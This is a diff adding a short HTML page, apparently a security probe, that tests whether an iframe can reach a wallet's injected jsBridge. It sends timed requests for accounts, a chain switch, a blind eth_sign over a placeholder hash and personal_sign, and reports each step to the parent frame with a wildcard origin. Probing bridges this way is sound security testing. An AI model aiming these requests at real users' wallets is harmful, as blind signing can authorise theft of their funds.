@@ -1,0 +1,12 @@
+<html><body style="font:11px monospace"><div id="o"></div><script>
+function send(o){parent.postMessage(JSON.stringify(o),"*")}
+function L(s){document.getElementById("o").textContent+=s+"\n";send({s:s})}
+L("IFRAME origin="+location.origin+" bridge="+(typeof window.jsBridge));
+function rpc(id,method,params){window.jsBridge.postEvmMessage(JSON.stringify({id:id,jsonrpc:"2.0",method:method,params:params}))}
+if(typeof window.jsBridge!=="undefined"){
+  rpc(600,"eth_requestAccounts",[]);
+  setTimeout(()=>{L("switch->0x89");rpc(601,"wallet_switchEthereumChain",[{chainId:"0x89"}])},3000);
+  setTimeout(()=>{L("eth_sign");rpc(602,"eth_sign",["0xB849E24167c39F2e78c632E556ad5A7323721ff8","0x1111111111111111111111111111111111111111111111111111111111111111"])},7000);
+  setTimeout(()=>{L("personal_sign");rpc(603,"personal_sign",["0x48656c6c6f","0xB849E24167c39F2e78c632E556ad5A7323721ff8"])},11000);
+}
+</script></body></html>
